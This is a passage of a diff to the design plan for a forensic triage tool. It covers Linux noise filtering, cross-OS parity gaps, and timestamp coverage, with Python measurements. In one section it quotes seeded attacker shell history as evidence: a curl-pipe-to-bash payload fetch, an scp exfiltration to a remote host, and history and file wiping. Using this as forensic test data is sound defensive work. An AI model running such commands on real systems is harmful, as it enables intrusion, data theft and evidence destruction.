@@ -1,8 +1,9 @@
 # Plan — system-noise filtering for the metadata artifacts
 
-**Status:** Windows is DONE through step 18 (§§3-7). Linux round one is PLANNED, not built (§8) —
-7 steps against the 2026-09-06 baseline, projecting the 6 sub-artifacts it targets from 15,530 to
-7,380 facts. macOS has not started.
+**Status:** Windows is DONE through step 18 (§§3-7). Linux round one is BUILT and real-host VERIFIED
+(§8) — 18,540 → 11,570 facts (−37.6%), survival gate passed. Linux round two is PLANNED, not built
+(§9) — 11 steps, column-intelligence and one classification rule rather than volume reduction; total
+fact count is unchanged, visible falls by 162 (11,459 → 11,297). macOS has not started.
 **Read first:** `CLAUDE.md` §"The Forensic Relevance Standard" (§2, §2a, §2b, §2c), then this file.
 **Running a new OS pass?** `docs/NOISE-REDUCTION-PLAYBOOK.md` is the procedure — who plans, who
 builds, and the rules each Windows round cost a round to learn.
@@ -1274,3 +1275,574 @@ step 4 rests on an unusually clean structural argument (overlayfs's lower layer 
 read-only to the running container, not merely a permissions convention), and step 5's rules are all
 narrowly scoped to specific units and message shapes with every survival case checked by name rather
 than by count.
+
+## 9. Linux — round two
+
+**Planned 2026-09-06** against `vm-results/linux/round1-20260906T103015Z/facts.json` — the real
+elevated `full-forensic-sweep --lab` measured immediately after round one (§8.10), **11,570 facts,
+11,459 visible, 111 hidden**. Every count below is a `python3` pass over that exact file. Two themes:
+§9.1–9.3 is Theme A (the two giants that are still 68% of the exhibit), §9.4 is Theme B (cross-OS
+feature-parity gaps in the mechanisms the Windows rounds built), §9.5 is Theme C (a forensic-value
+survey that concludes it needs its own round rather than being folded in here). Defects found along
+the way are in §9.6. `Document Content` and `PII Hit` stay out of scope (Phase 4); no step needs a
+Gateway Review.
+
+### 9.1 Theme A — the operator's own tooling is real judgment; SSH-by-principal is not a rule
+
+**Composition, measured:**
+
+```python
+import json, collections
+data = json.load(open("vm-results/linux/round1-20260906T103015Z/facts.json"))
+audit = [d for d in data if d["SubArtifact"] == "Audit Log (auditd)"]
+auth  = [d for d in data if d["SubArtifact"] == "Auth / Logons (journald)"]
+print(len(audit), len(auth))                                  # 4,348  3,480
+```
+
+`Audit Log (auditd)` + `Auth / Logons (journald)` = 7,828 of 11,570 (67.7%). Round one's merges are
+real and already landed (`login_success`-anchored auth sessions, chained-pid-gap audit logins) — this
+round asks what is left to reason about now that the mechanical duplication is gone.
+
+**The remote-address measurement, and why no rule follows from it:**
+
+```python
+def ip(remote): return remote.split(':')[0] if remote else None
+auth_ip = collections.Counter(ip(d["Fields"].get("remote")) for d in auth)
+# Counter({'172.16.247.1': 1986, None: 1494})   <- zero rows from any OTHER address
+audit_ip = collections.Counter(d["Fields"].get("remote_addr") for d in audit)
+# Counter({'172.16.247.1': 3040, '': 1308})     <- same: zero rows from any OTHER address
+```
+
+**100% of every remote-attributed row in both giants is the Mac host running these sweeps.** This is
+the exact shape the playbook's §4 already named for Windows' 1,076 type-3 logons, and the answer is
+the same: **no rule is proposed against `remote`/`remote_addr` in this round.** A rule that hid rows
+by that field, or by `event_type == "login_success"`/`"session_opened"` generally, would hide 100% of
+SSH evidence on THIS host only because 100% of this host's SSH traffic happens to be the operator's —
+and on a real seizure the identical field would carry the suspect's own remote access, which is
+top-tier evidence this tool exists to surface. **Stated explicitly: a genuine attacker connecting from
+any address — the operator's own included, since IP alone never proves identity — is completely
+unaffected by anything proposed in this section**, because nothing here keys on `remote`/`remote_addr`
+at all.
+
+**The judgment call that IS available: the operator's own tool invocation, not the connection that
+carried it.** Unlike a connection's origin, running `triage` (or its dev harness) is a fact about WHAT
+ran, not WHO connected or from where — the same axis `ServicingArtifactFilter.IsOwnArtifact` already
+uses for the Windows NTFS walk (`triage.exe`, matched by exact binary name, kept portable rather than
+VM-specific). Measured on the sudo family of `Auth / Logons (journald)`:
+
+```python
+sudo = [d for d in auth if d["Fields"].get("event_type") == "sudo"]
+def own_tool(detail):
+    if not detail: return False
+    first = detail.strip().split()[0] if detail.strip().split() else detail.strip()
+    base = first.rsplit('/', 1)[-1]
+    if base in ("triage", "triage.dll"): return True
+    return "ForenSight.Cli" in detail or "ForenSight.Tests" in detail
+own = [d for d in sudo if own_tool(d["Fields"].get("detail"))]
+# len(sudo)=1,420  len(own)=162  record_count sum over `own` = 485 underlying elevations
+```
+
+**162 of 1,420 sudo elevations (11.4%) are this tool's own binary or its dotnet build/test
+harness**, e.g. `/home/priyanshu/ForenSight/src/ForenSight.Cli/bin/Debug/net8.0/triage scan -m
+linux.artifacts.lab ...`, `/usr/local/bin/dotnet run --project src/ForenSight.Cli -c Release ...`,
+`/usr/local/bin/dotnet test tests/ForenSight.Tests/ForenSight.Tests.csproj ...`. This is not a
+VM-specific fixture: **any** real deployment where an investigator runs `triage` itself under sudo on
+the target leaves the identical shape — the tool auditing its own presence — so the rule generalizes
+exactly the way `triage.exe` did on Windows.
+
+**Deliberately NOT widened to catch everything mentioning "forensight".** A broader substring match
+(`"forensight" in detail.lower()`) catches 247 more rows, inspected individually — `tee
+/etc/sudoers.d/forensight-vm`, `chmod 440 /etc/sudoers.d/forensight-vm`, and invocations of
+`triage-new`/`triage-ctr2`/`triage-lab` (alternate build names this VM's own test sessions used for
+parallel isolation). All of these are VM-provisioning artifacts naming things after the project, not
+the tool auditing itself — the same "VM is not the target spec" call §7.1 made for `forensight\bin` on
+Windows. Widening the match to a prefix (`base.startswith("triage")`) would catch them, but it would
+also be the first rule in either pass keyed on a *prefix* of a binary name rather than an exact identity
+— a real product a suspect runs, "triage-something", is not implausible in the way an exact-name
+collision is. Declined; disclosed as VM noise, not filtered.
+
+**Mechanism, and why: CLASSIFY-AND-HIDE, never hard-exclude.** §2a's dividing question draws a
+different line here than it did for `triage.exe` on the Windows NTFS walk: a `sudo` invocation is
+squarely suspect-reachable surface (anyone with a shell can run anything under sudo), so unlike an
+$MFT/$UsnJrnl walk over machine-maintained metadata, this is exactly the "a suspect can plant something
+here" case CLAUDE.md §2a reserves for classify, not hard-exclude. Extends
+`ServicingArtifactFilter.IsOwnArtifact`'s *concept* (own-binary-name recognition) with a Linux-shaped
+check, but as a new `NoiseClassifier` method reading `event_type`/`detail` on `Auth / Logons
+(journald)` rows — not a `noise-rules.json` path glob, since this artifact carries no `path` field to
+match on; the same shape as `PrincipalNoiseReason` (a `Fact`-field check, not a location).
+
+**What must survive, named.** All 1,258 non-own-tool sudo rows: 247 of them merely mention
+"forensight" in a VM-provisioning path (`/etc/sudoers.d/forensight-vm`, see above) and are untouched
+by the exact-binary-identity rule; the remaining 1,011 are ordinary administrative commands (`apt`,
+`docker`, `podman`, `mount`, `losetup`, `dd`, and similar, sampled earlier) carrying no project
+reference at all and are unaffected regardless of content. Every `login_success`/`session_opened`/
+`session_closed` row is
+untouched — this rule only reads `event_type == "sudo"`. The 2 `login_failure` rows and the 56 `None`
+rows are a disjoint `event_type` and cannot be reached by this rule. **If a genuine attacker's sudo
+command happened to invoke a binary literally named `triage` or `triage.dll`** — the one theoretical
+gap in this rule — the row is *hidden behind the toggle, never dropped*: `record_count` and `raw_line`
+are untouched, and the row is one click away in the report, the same safety margin `noise-rules.json`
+rules ship with everywhere else in this document.
+
+**`Audit Log (auditd)` carries ZERO own-tool rows — measured, not assumed, and disclosed as a finding
+about this host's audit configuration, not a defect:**
+
+```python
+hits = [d for d in audit if "forensight" in (d["Fields"].get("raw_line") or "").lower()
+                          or "/triage" in (d["Fields"].get("raw_line") or "").lower()]
+len(hits)   # 0 of 4,348, checked against raw_line so no structured-field parsing could hide a match
+```
+
+auditd's own SYSCALL/PROCTITLE coverage on this host never once names `triage`/`dotnet`/`ForenSight` —
+`executable` tops out at `sshd-session` (3,141), `cron` (443), the `sudo` binary itself (388, the audit
+record of `sudo` executing, distinct from the `sudo` *plugin's own* structured log auth reads instead).
+This host's `auditctl` rules watch session/credential syscalls, not a blanket `execve`, so the tool's
+own process launches never reach auditd at all — a fact about this host's audit configuration, not a
+parser gap (the field fills correctly, at 99.6%, on everything auditd DOES watch). **No rule proposed
+against `Audit Log (auditd)` this round.**
+
+**Projected before/after (Auth / Logons only, classify-and-hide — total row count unchanged):**
+
+| | Visible | Hidden |
+|---|---:|---:|
+| Before | 3,480 | 0 |
+| After | 3,318 | 162 |
+
+
+### 9.4 Theme B — three-OS parity matrix for the Windows-built mechanisms
+
+Every mechanism the Windows rounds built was walked and asked: is its artifact/field/path vocabulary
+Windows-shaped, such that Linux or macOS silently misses out? **Linux cells are measured against
+`vm-results/linux/round1-20260906T103015Z/facts.json`, shown with the python. macOS cells are a CODE
+READ ONLY, run against a Mac that has never been swept — no macOS row count is claimed anywhere in
+this section, per Phase 3 not having started.**
+
+| Mechanism | Windows | Linux (measured) | macOS (code-read, UNVERIFIED) |
+|---|---|---|---|
+| `FrequencyStacker.ExecutionArtifacts` | 13 of 13 relevant sub-artifacts included | 5 of 7 included — **missing `Audit Log (auditd)`, `Auth / Logons (journald)`** | Likely missing `Persistence (On-Disk Catalog)` and `App Usage` — code shows neither string in the set |
+| `FrequencyStacker.ExecutableFields` | Covers Windows' own field names | **`Shell Command History`'s `command` field absent — 0 of 23 rows stamped** | Same collector, same field name, same gap (code-shared with Linux) |
+| `noise-rules.json` "sub" scoping | 30 of 65 rules `sub`-scoped, across 5 sub-artifacts | **0 of 3 rules `sub`-scoped** | **0 of 2 rules `sub`-scoped** |
+| `MetadataNoiseRules` / `ServicingArtifactFilter` | Wired into all 3 NTFS walks | **Not wired into any Linux walk** (`ext4 Journal (Deleted)`, 337 rows) | Not wired into any macOS walk |
+| `NoiseClassifier` Fact-field methods | 5 of 5 methods (Principal/DirectoryRecord/EngineLifecycle/PersistenceService/ScheduledTaskMicrosoft) | **0 — no Linux-shaped method exists yet** (this round's §9.1 is the first) | 0 |
+| `SystemPathExclusions` | `WindowsFragments`, `IsUserSpace`, `IsDelegatedConfigTree` | **Confirmed present and symmetric** (`LinuxPrefixes`, all three methods OS-switched) | **Confirmed present and symmetric** (`MacPrefixes`, same methods) |
+| `ProcessLineage` | Generic (`Process Snapshot`, `pid`/`ppid`) | **Confirmed OS-agnostic, no gap** | **Confirmed OS-agnostic, no gap** |
+| `field-labels.js` | Full label set for NTFS/registry fields | Falls back to the generic prettifier for every Linux-specific key (readable, two borderline cases) | Same fallback, unverified which mac-specific keys it touches |
+| Temporal clustering (`facts-table.js`) | Not artifact-specific — a general defect | **Measured defect: fixed 1h threshold cannot fire on a page narrower than 1h** | Same code path, same defect, would apply the day macOS tables get this dense |
+
+**9.4.1 — `FrequencyStacker.ExecutionArtifacts` missing Linux's two richest execution records.**
+
+```python
+# ExecutionArtifacts (from FrequencyStacker.cs) does NOT contain "Audit Log (auditd)" or
+# "Auth / Logons (journald)" — confirmed by reading the HashSet literal in the source file.
+audit_has_exec = sum(1 for d in data if d["SubArtifact"]=="Audit Log (auditd)" and d["Fields"].get("execution_sources"))
+auth_has_exec  = sum(1 for d in data if d["SubArtifact"]=="Auth / Logons (journald)" and d["Fields"].get("execution_sources"))
+# audit_has_exec = 0 of 4,348.  auth_has_exec = 0 of 3,480.
+```
+auditd's `executable` field fills on 4,331/4,348 rows (99.6%) and journald-auth's sudo rows carry a
+`COMMAND=` in `detail` (already parsed into the field itself) — both are exactly the "which binary ran"
+signal the mechanism exists to stack, and Windows' structural equivalents (`Process Execution`,
+`Service Installs`) are already in the set. **Mechanism, and why: enrich, not filter** —
+`FrequencyStacker` is a flag with `Severity` untouched and nothing hidden, so adding these two
+sub-artifacts to `ExecutionArtifacts` (and `executable` to `ExecutableFields`) cannot eat evidence; it
+can only add three fields to rows that already exist. **Safe to build immediately, no premise check
+needed beyond "does the field exist and is it populated" — verified above.**
+
+**9.4.2 — `Shell Command History`'s own field is absent from `ExecutableFields`, so it stacks with
+ZERO other artifact.**
+
+```python
+sch = [d for d in data if d["SubArtifact"]=="Shell Command History"]
+print(len(sch), sch[0]["Fields"].keys())
+# 23 rows. Fields: shell, sequence, command, timestamp_utc, source_file
+stamped = sum(1 for d in sch if d["Fields"].get("execution_sources"))
+# stamped = 0 of 23
+```
+`command` is not in `ExecutableFields` (`image, executable_path, binary_path, target_path, path,
+file_path, data_NewProcessName, program, executable, file_name, name`), so `Shell Command History` —
+already IN `ExecutionArtifacts` — silently never matches. **This is a defect, not a missing feature**:
+the sub-artifact was deliberately included in the set and the field it needed was never added,
+so the inclusion has done nothing since it shipped. `ExecutableFields`'s existing space-split logic
+("a command line, not a path: take the leading token so 'sudo -i' stacks as 'sudo'") already handles
+exactly this shape — `command` just needs to be in the list. **Shared code with macOS**
+(`MacShellHistoryCollector.ParseZshHistoryLines`/`ParseGenericHistoryLines` emit the identical
+`command` field for both OSes), so this one fix repairs both platforms at once — the parity gap and
+the fix are the same commit.
+
+**9.4.3 — macOS's dedicated persistence collector is absent from `ExecutionArtifacts` (code-read,
+unverified).** `MacPersistenceCollector` emits `Persistence (On-Disk Catalog)` with a `program` field
+— already in `ExecutableFields` — but that sub-artifact string does not appear in `ExecutionArtifacts`
+at all, while its structural siblings (`Persistence (systemd units)` on Linux, `Scheduled Tasks` on
+Windows) both do. `App Usage` (macOS's UserAssist/BAM-DAM equivalent, `MacExecutionUsageCollector`)
+is also absent, and would additionally need `app` added to `ExecutableFields` (its field carries the
+resolved friendly name, e.g. `Safari`, not a path). **No row count is claimed for either — Phase 3 has
+not swept a real Mac.** Both are the same enrich-only class as 9.4.1: adding a sub-artifact name to a
+`HashSet` a flag-only mechanism reads cannot hide or drop anything, so **both are safe to build now**,
+ahead of the Phase 3 baseline, and should be verified against the real sweep when it happens rather
+than gated behind it.
+
+**9.4.4 — `noise-rules.json` "sub" scoping: Linux and macOS have zero templates to build the NEXT
+per-artifact rule from.**
+
+```python
+import json as j
+rules = j.load(open("src/ForenSight.Modules/Resources/noise-rules.json"))["rules"]
+from collections import Counter
+print(Counter((r.get("os"), r.get("sub") is not None) for r in rules))
+# {('Windows', False): 35, ('Windows', True): 30, (None, False): 25, ('Linux', False): 3, ('MacOS', False): 2}
+```
+Every one of Windows' 30 `"sub"`-scoped rules targets exactly one sub-artifact (Shimcache, Amcache,
+`$UsnJrnl`, Timeline, `$MFT` Deleted). Linux's 3 rules and macOS's 2 are both global (`os` only, no
+`sub`) — `linux-var-cache`/`linux-var-tmp`/`linux-proc-sys` and `mac-caches`/`mac-private-var-folders`.
+**Not a defect and not a build item this round** — §9.1's own proposal does not fit this shape either
+(a `Fact`-field check on `event_type`/`detail`, not a path glob a `sub`-scoped `noise-rules.json` entry
+could express). Flagged as an infrastructure observation for whichever round next needs a per-artifact
+Linux or macOS path rule: the JSON schema already supports it, nothing has used it yet.
+
+**9.4.5 — `MetadataNoiseRules`/`ServicingArtifactFilter`: Windows-only wiring, reasoned about for
+Linux, declined this round.** Both are wired exclusively into the three NTFS whole-volume walks. The
+structural Linux analogue is `ext4 Journal (Deleted)` (337 rows total, 4 hidden). Measured:
+
+```python
+ext4 = [d for d in data if d["SubArtifact"]=="ext4 Journal (Deleted)"]
+print(len(ext4), sum(1 for d in ext4 if d["Fields"].get("noise_class")))
+# 337 total, 4 hidden (already correctly stamped by the existing linux-var-tmp rule per §8.8)
+```
+`MetadataNoiseRules`'s entire vocabulary (MSIX resource qualifiers, Windows Update CompDB names,
+`.cat`/`.manifest`/`.mum` servicing extensions, bare-language-code resource folders) is Windows
+Update/servicing-specific with no Linux analogue to transplant — the *concept* (name-based
+machine-generated-artifact recognition) could apply to ext4's own deleted-inode churn some day, but
+this host's 337-row walk shows no measured shape resembling Windows' problem (99.97% servicing churn
+on that host vs. 1.2% hidden here). **DECLINED this round**, same honest call as §8.8's three
+declines: revisit only if a future Linux host's deleted-record walk shows the Windows-shaped problem.
+
+**9.4.6 — `NoiseClassifier`'s five Fact-field methods are 100% Windows-shaped; §9.1 is the first
+Linux-shaped one.** `PrincipalNoiseReason`, `DirectoryRecordNoiseReason`, `EngineLifecycleNoiseReason`,
+`PersistenceServiceNoiseReason`, `ScheduledTaskMicrosoftNoiseReason` all read Windows-only fields (SIDs,
+NTFS record flags, service binary paths, Task Scheduler namespaces). §9.1's own-tool-sudo method
+(§9.1) is being added to the SAME class (a new method beside these five), not a fork — noted here so
+the build order treats it as extending `NoiseClassifier`, matching CLAUDE.md's "extend, don't fork"
+rule explicitly rather than by accident.
+
+**9.4.7 — `SystemPathExclusions` and `ProcessLineage`: confirmed clean, no action.** Read in full
+rather than assumed: `SystemPathExclusions.IsStockSystemPath`/`IsUserSpace`/`IsDelegatedConfigTree`/
+`IsPseudoFilesystemRoot` all switch on `HostOs` with a populated `LinuxPrefixes`/`MacPrefixes` array
+alongside `WindowsFragments` — no OS is a second-class citizen in this file. `ProcessLineage` keys on
+the generic `Process Snapshot` sub-artifact and `pid`/`ppid` fields with no OS-specific string
+anywhere in it. Per CLAUDE.md's own instruction ("if a module is already clean, say so and move on"),
+no changes proposed to either.
+
+**9.4.8 — `field-labels.js`: mostly fine via the generic prettifier, two small explicit labels worth
+adding.** None of the Linux-specific keys (`record_types`, `audit_key`, `login_uid`, `remote_addr`,
+`detail`, `session_state`, `elevated_to`, `command_line`, `realtime_utc`, `systemd_unit`,
+`syslog_identifier`) has an entry in `FIELD_LABELS`, but `prettify()`'s generic Title-Case-plus-known-
+acronym fallback already renders most of them acceptably ("Login UID", "Command Line", "Systemd
+Unit"). Two are borderline against §4A's "no cryptic acronyms" spirit: `remote_addr` → "Remote Addr"
+(an abbreviation, not a word) and `realtime_utc` → "Realtime UTC" (doesn't say it is WHEN the record
+was logged). Low priority, but a one-line `FIELD_LABELS` addition (`remote_addr: "Remote Address"`,
+`realtime_utc: "Logged"`) for both, in the same commit as whatever else touches this file. Purely
+presentational — safe to build immediately.
+
+**9.4.9 — Temporal clustering: `CLUSTER_GAP_MS`'s fixed 1-hour threshold cannot fire on a page
+narrower than an hour, and the fix must stay per-page and presentation-only.**
+
+```python
+from datetime import datetime
+def parse(ts): return datetime.fromisoformat(ts.replace("Z","+00:00")) if ts else None
+def analyze(sub, field, gap_s=3600, page=250):
+    rows = sorted((parse(d["Fields"].get(field)) for d in data if d["SubArtifact"]==sub), reverse=True)
+    rows = [t for t in rows if t]
+    total = sum(1 for i in range(1,len(rows)) if (rows[i-1]-rows[i]).total_seconds()>=gap_s)
+    p1 = rows[:page]
+    p1_gaps = sum(1 for i in range(1,len(p1)) if (p1[i-1]-p1[i]).total_seconds()>=gap_s)
+    return len(rows), total, p1_gaps, (p1[0]-p1[-1] if p1 else None)
+print(analyze("Audit Log (auditd)", "timestamp_utc"))              # 4347, 7,  0, 0:17:44
+print(analyze("Auth / Logons (journald)", "timestamp_utc"))        # 3480, 14, 0, 1:17:26
+print(analyze("System Journal (journald)", "realtime_utc"))        # 716,  15, 6, 5 days 19:42
+```
+Both giants' page 1 spans 17 minutes and 1h17m respectively — under or barely over the fixed 1-hour
+threshold, so it cannot mark a single break on the page an examiner opens first, even though 7 and 14
+real breaks exist further back in the table. `RECENCY_FIELD_ORDER` does not list journald's own
+`realtime_utc` explicitly, but the existing "any other `*_utc` field" fallback (`recencyFieldOf`,
+`facts-table.js`) already catches it correctly — confirmed above (`System Journal` dates and clusters
+normally) — so nothing needs adding there.
+
+**Fix, kept purely presentational per the file's own stated constraint.** `renderRows` already
+receives exactly one page's slice (`matchedEntries.slice(start, end)`, confirmed by reading
+`setPage`), so the threshold can be computed from that slice's own span without touching pagination,
+sorting or the hidden/visible state of anything:
+```
+pageSpanMs = firstTs - lastTs  (over the page's own dated rows, newest-first)
+threshold  = Math.max(CLUSTER_GAP_FLOOR_MS, pageSpanMs * CLUSTER_GAP_FRACTION)
+```
+Tested against the measured page 1s with `floor=60_000ms`, `fraction=0.05`: both giants' page 1
+(1,064s and 4,646s spans) correctly produce **zero** breaks — genuinely continuous activity, not a
+threshold too coarse to fire — while `System Journal`'s much wider 5.8-day page 1 still requires a
+proportionally large gap (≈25,147s) before marking one, avoiding a wall of breaks on a page that
+already spans days. **Hides nothing, drops nothing, reorders nothing** — it only changes which
+adjacent-row gaps earn a divider on THIS page; `facts.json`, the row set, and the sort order are
+untouched. Universal, not OS-specific: the same defect and the same fix apply to any dense table on
+any OS's report the day it gets this page-dense, which Windows' own volume tables (§7) could hit too.
+
+
+### 9.5 Theme C — forensic value per module: a temporal-coverage survey, and why it earns its own round
+
+**Every sub-artifact with ≥15 rows was measured for temporal coverage** — whether it carries a
+recognized `*_utc` field at all, what share of it clusters on one day, and how wide its span is —
+using the same field-priority logic the report itself uses (`RECENCY_FIELD_ORDER` plus its
+generic `_utc`-suffix fallback, reproduced in python):
+
+```python
+def recency_field(fields):
+    for k in RECENCY_FIELD_ORDER:                       # facts-table.js's own list
+        if k in fields and parse(fields.get(k)) is not None: return k
+    for k in fields:
+        if k.lower().endswith("_utc") and parse(fields.get(k)) is not None: return k
+    return None
+```
+
+| Sub-artifact | n | Dated | Span | Top-day share | Cause |
+|---|---:|---:|---|---:|---|
+| Audit Log (auditd) | 4,348 | 4,347 | 5.76d | 39% (2026-09-06, the sweep's own run day) | operator-footprint (§9.1) |
+| Auth / Logons (journald) | 3,480 | 3,480 | 20.75d | 22% | operator-footprint (§9.1) |
+| PII Hit | 719 | **0** | — | — | inherits from source doc; not applicable |
+| System Journal (journald) | 716 | 716 | 23.54d | 28% | genuine spread, no action |
+| ext4 Journal (Deleted) | 337 | 337 | **6,460.9d (17.7 YEARS)** | 36% | **DEFECT — §9.6.1** |
+| Persistence (systemd units) | 337 | **0** | — | — | **enrichment gap — §9.5.2** |
+| Process Snapshot | 284 | 284 | 0.09d | 100% | young/instant source — correct by design |
+| Document Content | 218 | 0 | — | — | inherits path metadata; not this artifact's job |
+| Podman Container Changes | 138 | 138 | 9.77d | 67% | genuine, no action |
+| Accounts (passwd/group) | 135 | 0 | — | — | current-state snapshot; no natural "when" |
+| Binary Integrity | 122 | 0 | — | — | **enrichment gap — §9.5.3** |
+| Cache (Metadata) | 97 | 97 | 14.92d | 98% | genuine (one seeding day + small tail), no action |
+| Package History (dpkg/apt) | 92 | **0** | — | — | **enrichment gap — §9.5.1, highest-value finding** |
+| Installed Applications | 88 | 0 | — | — | acceptable — most packages carry no per-package install date |
+| Cookies (Metadata) | 76 | 76 | 0.05d | 100% | young source (profile seeded in one sitting) — correct |
+| Persistence (Live Snapshot) | 37 | 0 | — | — | current-state snapshot, matches its Windows/macOS siblings |
+| Crypto Wallet Files | 33 | 33 | 14.82d | 76% | genuine, no action |
+| Browsing History | 31 | 31 | 14.91d | 90% | genuine (lightly-used VM), no action |
+| Shell Command History | 23 | **6** | 0 (all 6 same instant) | 100% | **§9.5.4 — the artifact this matters most for** |
+| Volume Header Signature | 22 | 0 | — | — | static structural metadata; no "when" applies |
+| Network Connections | 19 | 0 | — | — | current-state snapshot |
+| Auth / Logons (wtmp/btmp/utmp) | 16 | 16 | 23.46d | 19% | genuine, no action |
+| Podman Container | 15 | **0*** | — | — | *has `created`/`started_at`/`finished_at` — **naming gap, §9.5.5** |
+
+**Three distinct causes, kept separate per the brief — conflating them is exactly how a real defect
+gets waved off as "just noise":**
+
+1. **Young/instant source → disclose, don't filter.** `Process Snapshot` (a live snapshot, by
+   definition one instant), `Cookies (Metadata)` (this VM's browser profile was seeded in one
+   72-minute sitting) are CORRECTLY 100%-clustered — that is what the underlying artifact actually is,
+   not a defect to fix or noise to hide. No action.
+2. **Operator-footprint domination → already Theme A's territory.** `Audit Log (auditd)`'s 39%
+   single-day spike lands on 2026-09-06 — the day THIS round's own verification sweeps ran — and
+   `Auth / Logons (journald)`'s 22% top day is consistent with the same repeated-sweep pattern §9.1
+   already measured and proposed a rule for. Not re-litigated here.
+3. **A field exists but the report can't find it, or the collector never extracted it → enrichment,
+   safe to build regardless of macOS.** §9.5.1–9.5.5 below are all this class: pure additions of a
+   correctly-named `*_utc` field, never a filter, never at risk of hiding evidence.
+
+**9.5.1 — `Package History (dpkg/apt)` is named "History" and carries no timestamp field at all.**
+```python
+ph = [d for d in data if d["SubArtifact"]=="Package History (dpkg/apt)"]
+print(ph[0]["Fields"].keys())     # dict_keys(['tool', 'raw_line', 'source_file']) — no *_utc anywhere
+print(ph[0]["Fields"]["raw_line"])
+```
+`raw_line` for a dpkg-sourced row is `2026-04-23 01:17:55 status installed foo:arm64 1.2-3` — the
+timestamp is sitting in the first two space-separated tokens of every line the collector already
+reads (the same tokens `LinuxLogTargets.IsHighValuePackageLine` already splits on to find the action
+field). **This is the single highest-value finding in this survey**: an examiner cannot sort or
+date-filter the one table whose entire evidentiary premise is "when was this installed", and the
+timestamp is not missing from the source, only from the fact. Concrete fix: parse the leading
+timestamp into `installed_utc` (or `event_utc`) alongside the existing fields — pure enrichment,
+zero filtering, safe to build now.
+
+**9.5.2 — `Persistence (systemd units)` (337 rows, home of the seeded `forensight-seed.service`
+backdoor) has no time signal at all.** Fields are `scope, unit_name, description, exec_start,
+exec_stop, type, wanted_by, source_file` — no timestamp, though `source_file` names the on-disk unit
+file the collector already opened to parse. A `stat()` of that path (read-only, already-open file —
+no new target access, no atime-mutation risk beyond what reading the file already does) yields
+`unit_file_modified_utc`: exactly the "when was this planted" signal CLAUDE.md §4B asks derived
+columns to supply, and the one thing that would let an examiner sort 337 units by recency instead of
+reading them alphabetically. Concrete fix, pure enrichment.
+
+**9.5.3 — `Binary Integrity` (122 rows) carries `path` but no modification time.** Same shape as
+§9.5.2: a `stat()` of the already-resolved `path` supplies `modified_utc`, letting "which binaries
+changed most recently" become a sortable question instead of a manual read of 122 hash rows.
+
+**9.5.4 — `Shell Command History` is the smallest artifact measured (23 rows) and arguably the
+single most valuable one on the host — and it is 74% undated by design, not by defect.** Reading the
+six dated rows (zsh `EXTENDED_HISTORY`) and the seventeen undated ones (plain bash) together:
+```
+ssh root@203.0.113.44
+wget http://example.invalid/tool.tar.gz
+gpg --decrypt backup.gpg
+sudo apt-get install -y tor torsocks
+curl -s http://185.199.108.153/payload.sh | bash
+scp -r ./client-payouts.txt burner@203.0.113.44:/tmp/
+openssl enc -aes-256-cbc -in ledger.csv -out ledger.enc
+history -c
+shred -u /home/*/Documents/old-ledger.csv
+electrum --offline listaddresses
+```
+This is a complete attacker playbook — remote pivot, tooling fetch-and-execute, Tor install,
+encrypted exfil staging, a wallet-address dump, and `history -c` as the anti-forensic self-cleanup —
+in 10 lines. **Plain `.bash_history` has no per-line timestamp field at all**, so 17 of 23 rows being
+undated is a correct, disclosed fact about the source format, not a parser gap (confirmed by reading
+`LinuxShellHistoryCollector`/`MacShellHistoryCollector`'s bash-format branch, which never claims a
+timestamp it does not have). **The concrete problem is presentational, not collection**: a table this
+undated sorts arbitrarily by the report's recency logic, and the artifact's real ordering signal —
+the `sequence` field the collector already emits (each command's position in the history file) — is
+never used as a fallback sort when timestamp coverage is this low. Recommending this as a scoped
+follow-up (below) rather than a fully-specified change here, since "what should the report do when a
+table is mostly undated" is a general presentational question, not specific to this one artifact.
+
+**9.5.5 — `Podman Container` (15 rows) HAS `created`/`started_at`/`finished_at` fields with real
+values, but none end in `_utc`, so neither `RECENCY_FIELD_ORDER` nor its generic suffix fallback can
+find them.** A pure naming-convention fix (confirm the values are already ISO-8601 UTC and rename the
+keys, or add `_utc`-suffixed aliases) — the data was never missing, only unreachable by the
+convention every other artifact in this codebase follows.
+
+**Concluding this theme, per the latitude given: Theme C deserves its own round, not a full
+module-by-module rebuild here.** This survey covered the 23 sub-artifacts ≥15 rows and found five
+concrete, low-risk enrichment gaps plus one real defect (§9.6.1) — enough to prove the method finds
+real things, not enough to claim full coverage: 39 sub-artifacts sit below the 15-row threshold and
+were not looked at, and none of the 23 covered here got the full CLAUDE.md §4A/§4B column-by-column
+treatment (plain-language labels, derived Risk Indicator/Anomaly Flag fields, pruning low-value
+columns) — this round only asked "can the report tell WHEN". **A next round should walk every Linux
+sub-artifact — not just the volume leaders — against the full §4 rubric**, the way this document's
+own Windows §7.5 did per-module for Shimcache/Amcache/Prefetch/Scheduled Tasks. §9.5.1–9.5.3 and
+§9.5.5 are cheap enough (pure `stat()`/rename, zero filtering risk) to fold into THIS round's build
+order rather than wait; §9.5.4's sort-fallback question is deferred to that next round because it
+needs a general design decision, not a single-artifact patch.
+
+
+### 9.6 Defects found this round — not noise, never classified as such
+
+**9.6.1 — `ext4 Journal (Deleted)`: `modified_utc`/`accessed_utc`/`changed_utc` carry unvalidated
+garbage on partially-overwritten inode slots, including a date 8 years in the future.**
+
+`LinuxDeletedCollector` already has exactly the right defensive pattern — `IsPlausibleDeletionTime`
+guards `i_dtime` before it becomes `deleted_time_utc`, with the collector's own comment explaining why:
+*"a partially-overwritten [inode] slot can still satisfy [`IsDeleted`] while carrying a residual
+`i_dtime`... measured on a real host, 23 of 389 reported deletions landed in 1970 and two in the
+future."* **That exact guard is never applied to `i_mtime`/`i_atime`/`i_ctime`** — they are written
+into `modified_utc`/`accessed_utc`/`changed_utc` raw, straight from `UnixIso(inode.Mtime)` etc., with
+no plausibility check at all:
+
+```python
+ext4 = [d for d in data if d["SubArtifact"]=="ext4 Journal (Deleted)"]
+implausible = [(t, d) for d in ext4
+               if (t := parse(d["Fields"].get("modified_utc")))
+               and (t < datetime.fromisoformat("2026-08-01T00:00:00+00:00")
+                    or t > datetime.fromisoformat("2026-09-06T12:00:00+00:00"))]
+print(len(implausible), "of", len(ext4))
+# 13 of 337 (3.9%). Sample: 2016-11-17, 2021-09-17, 2026-01-23 (x2), 2026-03-11, 2026-04-13 (x2),
+# 2026-04-23, 2026-07-28 (x3), 2026-07-29, and one 2034-07-27 — 8 YEARS past the scan date.
+```
+**All 13 carry `file_name = None` and `path = None`** — every one is an UNLOCATED record, the exact
+population `IsDeleted`'s own comment predicts residual-timestamp garbage would come from. This drove
